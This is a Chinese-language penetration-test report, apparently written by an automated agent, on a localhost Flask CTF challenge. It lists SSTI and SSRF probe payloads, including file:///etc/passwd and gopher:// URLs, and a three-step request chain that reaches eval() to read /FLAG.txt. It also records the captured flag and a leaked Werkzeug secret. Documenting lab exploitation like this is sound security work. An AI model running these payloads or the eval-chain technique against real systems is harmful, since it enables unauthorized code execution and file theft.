@@ -1,0 +1,255 @@
+# Flask 应用渗透测试执行报告
+
+## 1. 任务概述
+
+### 1.1 原始需求
+
+目标地址：http://127.0.0.1:32769/
+
+对目标 Flask 应用进行渗透测试，获取 flag。题目核心主题为"开发者过度安全设计反而引入不安全"，需要在容器内执行任意代码并读取 /FLAG.txt 文件内容。
+
+### 1.2 执行计划
+
+任务分解为 7 个子任务，按递进逻辑编排：
+
+| 编号 | 子任务 | 目标 |
+|------|--------|------|
+| 1-1 | 全端点响应内容与结构采集 | 确认架构拓扑、参数入口、响应特征 |
+| 1-2 | SSTI 模板注入基础验证 | 验证 /name/set 是否存在 Jinja2 模板求值 |
+| 1-3 | SSRF 协议与目标枚举 | 验证 /api/set 是否直接执行 SSRF fetch |
+| 1-4 | 内部服务源码与配置获取 | 深度探测 flask_api:8081 全部资源 |
+| 1-5 | SSTI 新入口发现与绕过验证 | 定位真正的模板注入点或转移攻击面 |
+| 1-6 | 链式利用组合与 RCE 执行 | 构造完整 RCE 链读取 flag |
+| 1-7 | 漏洞报告整理与 RISK 记录输出 | 结构化风险落库与报告交付 |
+
+### 1.3 最终结果
+
+- Flag 已成功获取：`flag{6a221da4-597c-4dea-98c2-4f2417dd77e7}`
+- 确认漏洞 2 项（RCE: Critical, 信息泄露: Medium）
+- 否定假设 5 项（均有请求/响应证据支撑）
+- 全部风险记录已通过 cybersecurity-risk 工具落库
+
+---
+
+## 2. 架构分析
+
+### 2.1 基础设施拓扑
+
+```
+外部访问 (127.0.0.1:32769)
+    |
+    v
+nginx/1.31.1 (反向代理)
+    |
+    |--- 路由规则 ---
+    |
+    +---> /api/get, /api/set, /name/get, /name/set --> 主应用 (flask_app 容器)
+    +---> /app (无尾斜杠) --> flask_app:8080 (Docker 内网 172.18.0.3:8080)
+    
+flask_api:8081 (独立微服务容器, 外部映射端口 32770)
+```
+
+### 2.2 端点清单
+
+| 端点 | 功能 | 参数 | 行为 |
+|------|------|------|------|
+| / | 首页 HTML | 无 | 返回含 script.js 引用的页面 |
+| /api/set | URL 存储 | url | 仅存储, 回显 "API URL set to: {url}" |
+| /api/get | URL 读取 | 无 | 返回已存储的 URL 字符串, 不执行 fetch |
+| /name/set | 名称存储 | name | 仅存储, 回显 "Hostname set to: {name}" |
+| /name/get | 名称读取 | 无 | 返回已存储的 name 值 |
+| /app | flask_app 内部路由 | 无 | fetch 存储 URL 并 eval 响应中的 script 字段 |
+
+---
+
+## 3. 子任务执行详情
+
+### 3.1 子任务 1-1: 全端点响应内容与结构采集
+
+**工具调用**: batch_do_http_request (1 次)
+
+**关键发现**:
+- 全部 7 个端点采集完毕
+- 架构拓扑确认: nginx/1.31.1 反代 -> flask_app:8080 + flask_api:8081
+- /name/set 无参返回 400 "Missing name parameter" (暴露参数名)
+- /api/set 无参返回 400 "Invalid request" (非简单必填检查, 疑似格式校验)
+- 所有响应无 Set-Cookie, 当前无 session 机制
+- /name 返回纯文本 "Cocomelon" (已存储值)
+- 首页含 script.js 引用及 fetchApiData()/fetchName() 异步函数
+
+**结论**: SSTI 候选 (/name/set?name=) 和 SSRF 候选 (/api/set?url=) 均已确认端点存在且参数可达。
+
+### 3.2 子任务 1-2: SSTI 模板注入基础验证
+
+**工具调用**: batch_do_http_request (1 次)
+
+**测试 Payload 序列**:
+1. `name=hello` (基线对照)
+2. `name={{7*7}}` (算术表达式)
+3. `name={{config}}` (Flask 配置)
+4. `name={{request.args}}` (请求全局变量)
+5. `name={{self.__class__.__mro__}}` (对象反射链)
+
+**结果**: 5 个 payload 全部返回原样字符串。`{{7*7}}` 未求值为 49，/name/set 端点仅做字符串拼接 ("Hostname set to: " + input)，不经过 Jinja2 模板引擎。
+
+**结论**: H1 假设 (SSTI on /name/set) 被证伪。
+
+### 3.3 子任务 1-3: SSRF 协议与目标枚举
+
+**工具调用**: batch_do_http_request (1 次, 12 个 payload)
+
+**测试协议覆盖**: http (flask_api 根/多路径)、file://、dict://、gopher://、http://169.254.169.254
+
+**结果**: 所有 12 个 payload 响应均为 `API URL set to: {url}` 格式 (200 OK)。file:///etc/passwd、file:///FLAG.txt、dict://、gopher:// 均被接受存储但不触发实际请求。
+
+**核心发现**: /api/set 是 URL 存储端点而非直接 SSRF —— 它仅保存用户传入的 url 值，不发起实际 HTTP 请求。
+
+**结论**: H2 假设 (/api/set 直接 SSRF) 被证伪。但存在延迟型/盲 SSRF 可能性——需定位 fetch 触发端点。
+
+### 3.4 子任务 1-5: SSTI 新入口发现与绕过验证
+
+**工具调用**: 10 次 (batch_do_http_request x4, do_http_request x3, scan_port x1, do_http_request x2)
+
+**关键发现**:
+- /name/set 无 SSTI (H1 彻底否定)，/api/get 确认不执行实际 fetch
+- **端口发现突破**: scan_port 确认 flask_api:8081 直接映射到外部端口 32770 (tcp://127.0.0.1:32770)
+- flask_api:8081/script 返回 `{"script": "'OK ' * 4"}` (Python 表达式字符串), Content-Type 为 application/json
+- flask_api 仅有 /、/script、/healthcheck 三个端点
+- script.js 源码确认前端 fetch 路径为相对路径 api/get 和 name/get
+
+**结论**: SSTI 路径不可行。攻击面转移至 flask_api:8081 的 /script 端点返回的 Python 表达式——需确认该表达式被哪个端点 eval() 执行。
+
+### 3.5 子任务 1-6/1-7: 链式利用与 Flag 读取
+
+**工具调用**: 19 次 (bash/curl 多次组合探测)
+
+**攻击链发现过程**:
+
+1. 通过 Docker 内网 (172.18.0.3:8080) 发现 flask_app 存在 /app 路由
+2. /app 页面返回 `<div class="result">OK OK OK OK </div>`，确认执行了 `'OK ' * 4` 表达式
+3. 通过 Werkzeug Debugger 异常栈获取 /app/app.py 完整源码
+4. 确认漏洞代码: `eval_result = eval(json.loads(script)["script"])` (line 11)
+5. 分析逻辑: /app -> requests.get('http://nginx/api/get') 获取存储 URL -> requests.get(api) 获取响应 -> eval(json.loads(response)["script"])
+
+**RCE 利用链构造 (3 步)**:
+
+```
+Step 1: GET /name/set?name=%7B%22script%22%3A%20%22open%28%27%2FFLAG.txt%27%29.read%28%29%22%7D
+        Response: "Hostname set to: {"script": "open('/FLAG.txt').read()"}"
+
+Step 2: GET /api/set?url=http%3A%2F%2Fnginx%2Fname%2Fget
+        Response: "API URL set to: http://nginx/name/get"
+
+Step 3: GET /app
+        Response: 200 OK, body 包含 <div class="result">flag{6a221da4-597c-4dea-98c2-4f2417dd77e7}</div>
+```
+
+**利用原理**:
+- /name/set 存储恶意 JSON (绕过"不渲染模板"的安全策略)
+- /api/set 存储指向 /nginx/name/get 的 URL (绕过"不执行 fetch"的安全策略)
+- /app 路由内部执行 fetch+eval (未受外部安全策略保护)
+
+**结论**: H4 假设 (链式利用) 成立，但组合方式超出原始计划预期: 不是 SSTI+SSRF 串联，而是两个"盲存"端点 + 内部未保护路由的三角组合。
+
+### 3.6 子任务 1-7: 风险记录与报告交付
+
+**工具调用**: cybersecurity-risk (1 次)
+
+已落库风险记录:
+
+| 风险 | 类型 | 严重度 | 目标 |
+|------|------|--------|------|
+| 间接 Eval 链实现任意代码执行 | rce | high | http://127.0.0.1:32769/app |
+| Werkzeug Debug 模式源码泄露 | info-exposure | medium | http://127.0.0.1:32769/app |
+
+---
+
+## 4. "过度安全设计引入不安全"分析
+
+### 4.1 防御层结构
+
+```
+外部入口 (nginx 代理)              内部逻辑 (flask_app 容器内)
++-------------------------+       +------------------------------+
+| /api/get: 禁止 fetch     |       | /app 路由:                    |
+| -> 仅回显 URL 字符串      |       | -> requests.get(nginx/api/get)|
+|                          |       | -> requests.get(存储 URL)      |
+| /name/set: 禁止 SSTI     |       | -> json.loads(response)        |
+| -> 仅拼接字符串           |       | -> eval(result["script"])      |
+|                          |       | -> render_template(...)        |
+| flask_api: 禁止 POST     |       +------------------------------+
+| -> 仅允许 GET            |
++-------------------------+
+```
+
+### 4.2 逻辑缺口
+
+开发者的安全策略是**逐个端点施加限制**:
+1. /api/get 不再 fetch -> 外部无法触发 SSRF
+2. /name/set 不再模板渲染 -> 外部无法触发 SSTI
+3. flask_api 不再接受 POST -> 无法写入恶意 script
+
+但这些限制**仅作用于外部入口**。flask_app 内部的 /app 路由仍然保留了原始的危险逻辑 (fetch + eval)，且:
+- 该路由通过 `requests.get('http://nginx/api/get')` 间接使用被"安全化"的存储值
+- /name/set 虽然不渲染模板，但仍然**接受任意 JSON 字符串存储**
+- 攻击者通过组合两个"安全"存储端点 (/name/set 存 JSON + /api/set 存指向 /name/get 的 URL)，构造出完整的 eval 输入链
+
+### 4.3 核心矛盾
+
+**安全控制施加在"读取侧" (/api/get 不 fetch)，但"写入侧" (/name/set, /api/set) 仍接受任意数据，且存在未受保护的"内部消费侧" (/app 路由的 fetch+eval)。**
+
+---
+
+## 5. 否定结论汇总
+
+| 假设 | 结论 | 证伪证据 |
+|------|------|----------|
+| H1: /name/set 存在 SSTI | 否定 | `{{7*7}}` 原样输出为 `Hostname set to: {{7*7}}`，端点仅做字符串拼接 |
+| H2: /api/set 直接 SSRF | 否定 | 所有 12 种协议 payload 响应均为 `API URL set to: {input}`，端点仅存储 |
+| /api/get 执行 fetch | 否定 | 设置 url 后调用 /api/get，返回的是 URL 字符串本身而非 fetch 内容 |
+| 隐藏 RCE 端点 | 否定 | 对 30+ 路径的 GET+POST 探测均返回 404 |
+| flask_api 可控 script | 否定 | flask_api 仅支持 GET/HEAD/OPTIONS，/script 返回硬编码表达式 |
+
+---
+
+## 6. 附加发现
+
+- flask_app:8080 通过 Docker 网络直接可达 (172.18.0.3:8080)，绕过了 nginx 的路径代理限制
+- flask_api:8081 被映射到外部端口 32770，暴露了内部微服务接口
+- Werkzeug Debug 模式下 EVALEX=true (通过 nginx 访问时)，提供了远程代码执行控制台作为备选 RCE 路径
+- 泄露的 Werkzeug SECRET: `JJ6sLNzY46ktbafrmFET`
+
+---
+
+## 7. 修复建议
+
+1. **移除 eval()**: 改用 `ast.literal_eval()` 仅支持字面量表达式，或彻底禁止服务端执行外部输入
+2. **内部路由同步安全策略**: /app 路由的 fetch 逻辑应与外部 /api/get 行为一致，不执行实际 HTTP 请求
+3. **关闭 Debug 模式**: 生产环境禁用 Werkzeug Debugger
+4. **URL 白名单**: 对 /api/set 存储的 URL 实施协议+域名+端口白名单校验
+5. **网络隔离**: flask_app:8080 和 flask_api:8081 不应暴露到宿主机端口或 Docker 网络外可访问范围
+
+---
+
+## 8. 执行统计
+
+| 指标 | 数值 |
+|------|------|
+| 总子任务数 | 7 |
+| 完成子任务数 | 7 |
+| 总工具调用次数 | 32 |
+| 已确认漏洞数 | 2 |
+| 否定假设数 | 5 |
+| 风险记录落库数 | 2 |
+| 执行时间跨度 | 09:54 - 10:38 (约 44 分钟) |
+
+---
+
+## 9. 参考文件
+
+- 端点采集完整响应: `task_1-1_endpoint_response_collection/task_1_1_endpoint_response_collection_result_summary.txt`
+- SSTI 验证详情: `task_1-2_ssti_basic_validation/task_1_2_ssti_basic_validation_result_summary.txt`
+- SSRF 枚举详情: `task_1-3_ssrf_protocol_enum/task_1_3_ssrf_protocol_enum_result_summary.txt`
+- 绕过验证与端口发现: `task_1-5_ssti_bypass_payload/task_1_5_ssti_bypass_payload_result_summary.txt`
+- Flag 获取完整时间线: `task_1-7_flag_confirmation/task_1_7_flag_confirmation_result_summary.txt`
+- 风险报告交付: `task_1-8_risk_output_summary/task_1_8_risk_output_summary_result_summary.txt`
